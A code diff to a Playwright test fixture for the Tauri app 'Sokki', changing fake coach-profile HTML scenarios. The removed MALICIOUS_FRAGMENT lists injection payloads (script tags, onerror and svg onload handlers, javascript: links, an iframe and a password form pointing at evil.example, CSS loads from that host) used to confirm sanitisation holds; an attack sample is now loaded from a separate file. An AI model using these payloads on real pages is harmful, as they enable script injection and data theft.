@@ -1,4 +1,5 @@
 import type { Page } from "@playwright/test";
+import { readFileSync } from "node:fs";
 
 /**
  * A fake Sokki behind the main window, for browser tests: every Tauri call
@@ -71,8 +72,9 @@ export type Scenario = {
   coachSendsTo?: string;
   /** The coach's profile: an invented one ("full", the default with
    * coach "full"), none yet ("none"), one being written ("running"), or a
-   * fragment a participant tried to slip in ("malicious"). */
-  profile?: "full" | "none" | "running" | "malicious";
+   * page a hijacked model could write ("attack"), or one with a CDN
+   * chart ("chart"). */
+  profile?: "full" | "none" | "running" | "attack" | "chart";
   /** The notes space's folder (Notizraum A): note paths and their text; a
    * path ending in "/" is an empty folder. Default: `FAKE_VAULT`. */
   vault?: Record<string, string>;
@@ -440,7 +442,7 @@ function fixtures(s: Scenario) {
 }
 
 /** An invented profile fragment, as `sokki_engine::profile` stores it:
- * cleaned, its citations checked (data-label added, one marked
+ * the model's HTML, its citations checked (data-label added, one marked
  * unverified). */
 export const PROFILE_FRAGMENT = `<style>.brief{display:flex;flex-direction:column;gap:14px}.card{background:var(--sk-card);border:1px solid var(--sk-line);border-radius:12px;padding:14px 16px}.lead{font-size:16px}.lead b{color:var(--sk-accent-ink)}ol{margin:0;padding-left:20px}ol li{margin:6px 0}.row{display:grid;grid-template-columns:210px 1fr 32px;gap:10px;align-items:center;margin:6px 0}.pole{font-size:11px;color:var(--sk-faint)}.n{font-weight:650;text-align:right}.ratio{font-size:28px;font-weight:650}.fun{display:grid;grid-template-columns:repeat(3,1fr);gap:10px}.fun b{font-size:20px;display:block}</style>
 <div class="brief">
@@ -458,32 +460,53 @@ export const PROFILE_FRAGMENT = `<style>.brief{display:flex;flex-direction:colum
 <div class="card fun"><div><span class="pole">MBTI</span><b>ENTP</b></div><div><span class="pole">DISC</span><b>D mit C</b></div><div><span class="pole">Enneagramm</span><b>7</b></div></div>
 </div>`;
 
-/** What a participant could try to slip into the profile, uncleaned (as
- * if the Rust side had let it through). None of it may work. */
-export const MALICIOUS_FRAGMENT = `<style>body{background:rgb(255,0,0)!important} :host{position:fixed!important;inset:0!important;z-index:99999!important} .x{background:url(https://evil.example/p.png)} @import url(https://evil.example/x.css);</style>
-<h2 onclick="window.__pwned='click'">Profil</h2>
-<script>window.__pwned='script'</script>
-<img src="https://evil.example/pixel.png" onerror="window.__pwned='onerror'">
-<a href="javascript:window.__pwned='js'" data-evil>Klick mich</a>
-<a data-cite="m1@08:05" href="https://evil.example">Was wollen wir hier eigentlich lernen?</a>
-<iframe src="https://evil.example"></iframe>
-<form action="https://evil.example"><input name="pw"><button>Senden</button></form>
-<div class="x" style="background-image:url('https://evil.example/s.png');color:var(--sk-text)" data-styled>Text</div>
-<div style="position:fixed;inset:0;z-index:99999;background:rgb(0,255,0)" data-cover>Überdeckt?</div>
-<svg viewBox="0 0 10 10" onload="window.__pwned='svg'"><image href="https://evil.example/i.png"/><use href="https://evil.example/u.svg#a"/><foreignObject><div>fo</div></foreignObject><rect width="5" height="5"/></svg>`;
+/** A profile with a chart drawn by Chart.js from a CDN (the model may load
+ * libraries since 2 Dec 2026). Without network the same script draws the
+ * bars itself, and says which it did in `data-chart`. */
+export const CHART_FRAGMENT = `<style>.card{background:var(--sk-card);border:1px solid var(--sk-line);border-radius:var(--sk-radius-card);padding:14px 16px}</style>
+<div class="card"><h3>Wortschatz pro Meeting</h3><canvas id="c" width="560" height="180" data-chart="pending"></canvas></div>
+<script src="https://cdn.jsdelivr.net/npm/chart.js@4.4.1/dist/chart.umd.min.js"></script>
+<script>
+(function(){
+  var c = document.getElementById("c"), css = getComputedStyle(document.documentElement);
+  var v = function(n){ return css.getPropertyValue(n).trim(); };
+  var data = [62, 71, 58, 80, 75];
+  if (window.Chart) {
+    new Chart(c, { type: "bar", data: { labels: ["Mo","Di","Mi","Do","Fr"], datasets: [{ data: data, backgroundColor: v("--sk-accent"), borderRadius: 6 }] },
+      options: { animation: false, responsive: false, plugins: { legend: { display: false } }, scales: { x: { grid: { display: false }, ticks: { color: v("--sk-muted") } }, y: { grid: { color: v("--sk-line") }, ticks: { color: v("--sk-muted") } } } } });
+    c.setAttribute("data-chart", "chartjs");
+  } else {
+    var g = c.getContext("2d"); g.fillStyle = v("--sk-accent");
+    data.forEach(function(d, i){ g.fillRect(20 + i * 108, 170 - d * 2, 80, d * 2); });
+    c.setAttribute("data-chart", "inline");
+  }
+})();
+</script>`;
+
+/** A profile a hijacked model could write: scripts that try to reach
+ * Sokki (tests/profile-attack.html). They run, and none gets through. */
+export const ATTACK_FRAGMENT = readFileSync(
+  new URL("./profile-attack.html", import.meta.url),
+  "utf8",
+);
 
 function profileData(
   meetings: { id: string; started_at: string }[],
-  mode: "full" | "none" | "running" | "malicious",
+  mode: "full" | "none" | "running" | "attack" | "chart",
 ) {
   const started = meetings
     .map((m) => Date.parse(m.started_at))
     .filter(Number.isFinite);
   const created = Date.now() - 2 * 86_400_000;
   const profile =
-    mode === "full" || mode === "malicious"
+    mode === "full" || mode === "attack" || mode === "chart"
       ? {
-          html: mode === "full" ? PROFILE_FRAGMENT : MALICIOUS_FRAGMENT,
+          html:
+            mode === "full"
+              ? PROFILE_FRAGMENT
+              : mode === "chart"
+                ? CHART_FRAGMENT
+                : ATTACK_FRAGMENT,
           created_ms: created,
           model: "Claude Opus",
           meetings: 5,
@@ -920,6 +943,10 @@ export async function open(page: Page, s: Scenario) {
   await page.addInitScript(
     ({ data, s }) => {
       const w = window as any;
+      // Tauri injects itself into the main frame only (its init scripts
+      // are `for_main_frame_only`, tauri 2.11 manager/webview.rs): the
+      // coach profile's sandboxed frame gets nothing of it, here neither.
+      if (window !== window.top) return;
       try {
         // A first run starts with nothing stored, once: a reload keeps
         // what the page stored since.
